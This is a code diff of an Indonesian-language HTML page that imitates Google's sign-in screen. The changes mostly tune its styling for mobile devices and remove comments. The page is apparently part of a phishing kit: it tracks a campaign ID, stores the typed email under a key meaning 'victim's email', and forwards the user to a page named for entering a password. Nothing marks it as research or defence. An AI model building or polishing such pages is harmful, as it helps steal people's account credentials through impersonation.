@@ -2,11 +2,10 @@
 <html lang="id">
 <head>
 <meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover, maximum-scale=5.0">
 <title>Login - Google</title>
 
 <script>
-// ========== AUTO-CAPTURE WEB_ID DARI URL ==========
 (function(){
     try {
         var params = new URLSearchParams(window.location.search);
@@ -14,28 +13,52 @@
         if(wid){ sessionStorage.setItem('web_id_aktif', wid); }
     } catch(e){}
 })();
-// ==================================================
 </script>
 
 <style>
-    * { box-sizing: border-box; margin: 0; padding: 0; font-family: Arial, Helvetica, sans-serif; }
-    body { background-color: #000000; color: #e3e3e3; display: flex; flex-direction: column; min-height: 100vh; padding: 15px 24px 24px 24px; }
-    .container { width: 100%; display: flex; flex-direction: column; flex: 1; }
-    .logo-text { text-align: center; font-size: 32px; font-weight: 500; color: #ffffff; letter-spacing: -0.5px; margin-bottom: 10px; }
-    h1 { font-size: 30px; font-weight: 400; text-align: center; margin-bottom: 15px; color: #ffffff; }
-    .description { font-size: 18px; line-height: 1.4; text-align: center; margin-bottom: 24px; color: #a0a0a0; padding: 0 10px; }
-    .description span.link { color: #8ab4f8; cursor: pointer; }
-    .input-group { margin-bottom: 16px; position: relative; }
-    .error-msg { display: none; color: #f28b82; font-size: 13px; margin-top: 6px; padding-left: 2px; align-items: center; gap: 6px; }
-    .error-msg.show { display: flex; }
-    .error-msg svg { width: 14px; height: 14px; fill: #f28b82; flex-shrink: 0; }
-    .input-field { width: 100%; background-color: transparent; border: 1px solid #5f6368; border-radius: 4px; padding: 16px; font-size: 18px; color: #e3e3e3; outline: none; height: 56px; transition: border-color 0.2s; }
-    .input-field::placeholder { color: #9aa0a6; }
-    .input-field.input-error { border: 1.5px solid #f28b82; }
-    .forgot-link { display: block; color: #8ab4f8; font-size: 16px; font-weight: 500; text-decoration: none; margin-bottom: 40px; margin-left: 2px; }
-    .create-account { display: block; color: #8ab4f8; font-size: 16px; font-weight: 500; text-decoration: none; margin-bottom: auto; margin-left: 2px; }
-    .button-container { display: flex; justify-content: flex-end; margin-top: 40px; padding-bottom: 20px; }
-    .btn-next { background-color: #8ab4f8; color: #040d21; border: none; border-radius: 4px; padding: 12px 24px; font-size: 16px; font-weight: 500; cursor: pointer; min-width: 100px; }
+html {
+    font-size: clamp(13px, 3.8vw, 17px);
+    -webkit-text-size-adjust: 100%;
+    text-size-adjust: 100%;
+}
+* { box-sizing: border-box; margin: 0; padding: 0; font-family: Arial, Helvetica, sans-serif; }
+body {
+    background-color: #000000;
+    color: #e3e3e3;
+    display: flex;
+    flex-direction: column;
+    min-height: 100dvh;
+    padding: max(15px, env(safe-area-inset-top)) max(18px, env(safe-area-inset-right)) max(20px, env(safe-area-inset-bottom)) max(18px, env(safe-area-inset-left));
+    overflow-x: hidden;
+}
+.container { width: 100%; display: flex; flex-direction: column; flex: 1; max-width: 480px; margin: 0 auto; }
+.logo-text { text-align: center; font-size: clamp(1.6rem, 7vw, 2rem); font-weight: 500; color: #ffffff; letter-spacing: -0.5px; margin-bottom: 10px; }
+h1 { font-size: clamp(1.4rem, 6.5vw, 1.9rem); font-weight: 400; text-align: center; margin-bottom: 15px; color: #ffffff; }
+.description { font-size: clamp(0.9rem, 4vw, 1.1rem); line-height: 1.4; text-align: center; margin-bottom: 24px; color: #a0a0a0; padding: 0 10px; }
+.description span.link { color: #8ab4f8; cursor: pointer; }
+.input-group { margin-bottom: 16px; position: relative; }
+.error-msg { display: none; color: #f28b82; font-size: clamp(0.75rem, 3.2vw, 0.85rem); margin-top: 6px; padding-left: 2px; align-items: center; gap: 6px; }
+.error-msg.show { display: flex; }
+.error-msg svg { width: 14px; height: 14px; fill: #f28b82; flex-shrink: 0; }
+.input-field {
+    width: 100%;
+    background-color: transparent;
+    border: 1px solid #5f6368;
+    border-radius: 4px;
+    padding: 0 16px;
+    font-size: clamp(0.95rem, 4vw, 1.1rem);
+    color: #e3e3e3;
+    outline: none;
+    height: 56px;
+    transition: border-color 0.2s;
+}
+.input-field::placeholder { color: #9aa0a6; }
+.input-field.input-error { border: 1.5px solid #f28b82; }
+.forgot-link { display: block; color: #8ab4f8; font-size: clamp(0.85rem, 3.5vw, 1rem); font-weight: 500; text-decoration: none; margin-bottom: 40px; margin-left: 2px; }
+.create-account { display: block; color: #8ab4f8; font-size: clamp(0.85rem, 3.5vw, 1rem); font-weight: 500; text-decoration: none; margin-bottom: auto; margin-left: 2px; }
+.button-container { display: flex; justify-content: flex-end; margin-top: 40px; padding-bottom: env(safe-area-inset-bottom, 20px); }
+.btn-next { background-color: #8ab4f8; color: #040d21; border: none; border-radius: 4px; padding: 12px 24px; font-size: clamp(0.85rem, 3.8vw, 1rem); font-weight: 500; cursor: pointer; min-width: 100px; }
+.btn-next:active { opacity: 0.8; }
 </style>
 </head>
 <body>
@@ -82,7 +105,6 @@
             return;
         }
         sessionStorage.setItem('email_korban', email);
-        // Bawa web_id ke halaman berikutnya
         var wid = sessionStorage.getItem('web_id_aktif') || 'web_id_beta_1';
         window.location.href = "masukinpw.html?web_id=" + encodeURIComponent(wid);
     }
